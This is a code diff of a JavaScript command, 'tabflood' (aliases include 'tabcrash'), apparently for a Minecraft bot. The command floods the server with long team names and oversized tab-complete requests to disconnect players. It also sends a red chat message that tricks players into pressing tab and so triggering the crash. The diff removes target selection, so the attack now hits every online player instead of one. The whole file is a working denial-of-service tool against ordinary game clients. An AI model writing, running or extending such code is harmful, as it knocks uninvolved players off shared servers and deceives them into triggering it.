@@ -1,8 +1,8 @@
 'use strict';
 
-const { cleanName, isUuid, isIp, regexProblem } = require('../filter');
+const { cleanName } = require('../filter');
 
-// The target presses tab on `team list A`, so every team name starts with a
+// The player presses tab on `team list A`, so every team name starts with a
 // capital A. The server filters that argument case-sensitively, and a lower
 // case a is a different filter: the payload would then be empty.
 const FILTER = 'A';
@@ -23,6 +23,7 @@ function teamName(index, length) {
     return `${tag}${'x'.repeat(length - tag.length)}`;
 }
 
+// There is no target: the first plain word is the option, the rest are flags.
 function parseArgs(args) {
     const rest = [];
     let teams = DEFAULT_TEAMS;
@@ -50,53 +51,11 @@ function parseArgs(args) {
         rest.push(arg);
     }
     return {
-        target: String(rest[0] ?? '').trim(),
-        option: String(rest[1] ?? 'all').trim().toLowerCase(),
+        option: String(rest[0] ?? 'all').trim().toLowerCase(),
+        extra: rest.slice(1).join(' ').trim(),
         teams,
         length
     };
-}
-
-// The same shapes `kick` takes: a name, an address, a uuid, a regex or a
-// selector. The bot is never a target.
-function parseTarget(raw) {
-    const text = String(raw || '').trim();
-    if (!text) return null;
-    const selector = text.match(/^@([aprs])(\[[^\]]*\])?$/i);
-    if (selector) return { kind: 'selector', value: `@${selector[1].toLowerCase()}${selector[2] || ''}` };
-    if (text.startsWith('re:')) return parseRegex(text.slice(3));
-    if (text.length > 2 && text.startsWith('/') && text.endsWith('/')) {
-        return parseRegex(text.slice(1, -1));
-    }
-    if (isUuid(text)) return { kind: 'uuid', value: text.toLowerCase().replace(/-/g, '') };
-    if (isIp(text)) return { kind: 'ip', value: text };
-    return { kind: 'name', value: cleanName(text) };
-}
-
-function parseRegex(pattern) {
-    const problem = regexProblem(pattern);
-    if (problem) return { kind: 'regex-refused', value: problem };
-    return { kind: 'regex', value: new RegExp(pattern, 'i') };
-}
-
-function matches(bot, player, spec) {
-    const name = cleanName(player?.name || player?.username);
-    if (spec.kind === 'selector') return true;
-    if (spec.kind === 'name') {
-        if (name.toLowerCase() === spec.value.toLowerCase()) return true;
-        return typeof bot.onlinePlayer === 'function' && bot.onlinePlayer(spec.value) === player;
-    }
-    if (spec.kind === 'uuid') {
-        return String(player?.uuid || '').toLowerCase().replace(/-/g, '') === spec.value;
-    }
-    if (spec.kind === 'ip') {
-        const ips = bot.filter?.playerIps?.(player);
-        if (!ips) return false;
-        for (const ip of ips) if (String(ip).trim() === spec.value) return true;
-        return false;
-    }
-    if (spec.kind === 'regex') return spec.value.test(name);
-    return false;
 }
 
 // One team is added with runTracked first. If the server refuses that name
@@ -165,9 +124,9 @@ async function floodTabComplete(bot, registry) {
     return { ok: true, requested, roots: roots.size };
 }
 
-// The target has to press tab themselves: the oversized suggestions packet only
-// goes out as an answer to their own tab_complete request.
-function notify(ctx, player, length) {
+// Every player has to press tab themselves: the oversized suggestions packet
+// only goes out as an answer to their own tab_complete request.
+function notify(ctx, player) {
     if (!/^[A-Za-z0-9_]{1,16}$/.test(String(player?.name || ''))) return false;
     const text = `Press tab at the end of this: team list ${FILTER}`;
     const component = JSON.stringify({ text, color: 'red' });
@@ -178,25 +137,24 @@ module.exports = {
     name: 'tabflood',
     aliases: ['tabcrash', 'tabc', 'tabcr', 'tabk'],
     description:
-        'Disconnect one online player with oversized tab-complete data. ' +
-        'The target must press tab on `team list A`',
-    usage: 'tabflood <player|ip|uuid|re:pattern|/pattern/|@a> [all|teams|tab|stop] ' +
-        '[--teams N] [--length N]',
+        'Disconnect every online player with oversized tab-complete data. ' +
+        'Each player must press tab on `team list A`',
+    usage: 'tabflood [all|teams|tab|stop] [--teams N] [--length N]',
     level: 'trusted',
     hover: [
         'all: add the long teams, then tab-complete every root command the bot knows',
-        'teams: only add the long teams, and tell the target to press tab',
+        'teams: only add the long teams, and tell every player to press tab',
         'tab: only ask the server to tab-complete every root command',
         'stop: remove the teams this command added',
         `teams: default ${DEFAULT_TEAMS}, length: default ${DEFAULT_LENGTH} characters`,
+        'No target: the flood applies to every player on the server',
         'Every command goes through the core command block, never chat'
     ],
 
     async execute(ctx) {
         const parsed = parseArgs(ctx.args);
 
-        // `stop` takes the word, so a player called "stop" is not a target.
-        if (String(ctx.args[0] || '').trim().toLowerCase() === 'stop') {
+        if (parsed.option === 'stop') {
             const names = ctx.bot.tabfloodTeams instanceof Set ? [...ctx.bot.tabfloodTeams] : [];
             if (!names.length) return ctx.reply('No teams to remove.');
             let removed = 0;
@@ -205,13 +163,14 @@ module.exports = {
             return ctx.reply(`Removed ${removed} team${removed === 1 ? '' : 's'}.`);
         }
 
-        if (!parsed.target) {
-            return typeof ctx.help === 'function'
-                ? ctx.help(this.name)
-                : ctx.reply(`Usage: ${ctx.prefix}${this.usage || this.name}`);
-        }
         if (!OPTIONS.includes(parsed.option)) {
             return ctx.reply(`Unknown option "${parsed.option}". Options: ${OPTIONS.join(', ')}.`);
+        }
+        if (parsed.extra) {
+            return ctx.reply(
+                `Unexpected argument "${parsed.extra}". Tabflood has no target: ` +
+                `usage: ${ctx.prefix || ''}${this.usage || this.name}`
+            );
         }
         if (!Number.isFinite(parsed.teams) || parsed.teams < 1 || parsed.teams > MAX_TEAMS) {
             return ctx.reply(`Teams must be a whole number from 1 to ${MAX_TEAMS}.`);
@@ -220,26 +179,15 @@ module.exports = {
             return ctx.reply(`Length must be a whole number from ${MIN_LENGTH} to ${MAX_LENGTH}.`);
         }
 
-        const spec = parseTarget(parsed.target);
-        if (!spec) return ctx.reply(`Invalid target: ${parsed.target}`);
-        if (spec.kind === 'regex-refused') {
-            return ctx.reply(spec.value === 'Invalid regex.'
-                ? `Invalid regex: ${parsed.target}`
-                : `Tabflood regex refused: ${spec.value.replace(/^Filter regex refused: /, '')}`);
-        }
-        if (spec.kind === 'name' && typeof ctx.resolveName === 'function') {
-            spec.value = await ctx.resolveName(spec.value);
-        }
-
         const bot = ctx.bot;
         if (!bot?.core) return ctx.reply('Core is not ready; nothing was sent.');
+
+        // No target selection: every online player except the bot gets the flood.
         const online = bot.online instanceof Map ? [...bot.online.values()] : [];
         const self = cleanName(bot.server?.username);
-        const everyone = online.filter(player => player?.name && cleanName(player.name) !== self);
-        const hits = everyone.filter(player => matches(bot, player, spec));
-        if (!hits.length) return ctx.reply(`Nobody online matches ${parsed.target}.`);
+        const hits = online.filter(player => player?.name && cleanName(player.name) !== self);
+        const label = hits.length ? hits.map(player => player.name).join(', ') : 'all players';
 
-        const label = hits.map(player => player.name).join(', ');
         const wantTeams = parsed.option === 'all' || parsed.option === 'teams';
         const wantTab = parsed.option === 'all' || parsed.option === 'tab';
 
@@ -251,7 +199,7 @@ module.exports = {
             teamCount = built.names.length;
             teamLength = built.length;
             bot.tabfloodTeams = new Set(built.names);
-            for (const player of hits) notify(ctx, player, teamLength);
+            for (const player of hits) notify(ctx, player);
             if (parsed.option === 'teams') {
                 return ctx.reply(
                     `Created ${teamCount} team(s) of ${teamLength} characters for ${label}. ` +
@@ -274,12 +222,12 @@ module.exports = {
             return ctx.reply(
                 `Flooding ${label}: ${teamCount} team(s) of ${teamLength} characters and ` +
                 `${tabRequested} tab-complete request(s). ` +
-                `The target must press tab on: team list ${FILTER}`
+                `The players must press tab on: team list ${FILTER}`
             );
         }
         return ctx.reply(
             `Asked the server to tab-complete ${tabRequested} root command(s). ` +
-            `For the oversized suggestions packet, run: ${ctx.prefix || ''}tabflood ${parsed.target} teams`
+            `For the oversized suggestions packet, run: ${ctx.prefix || ''}tabflood teams`
         );
     }
 };
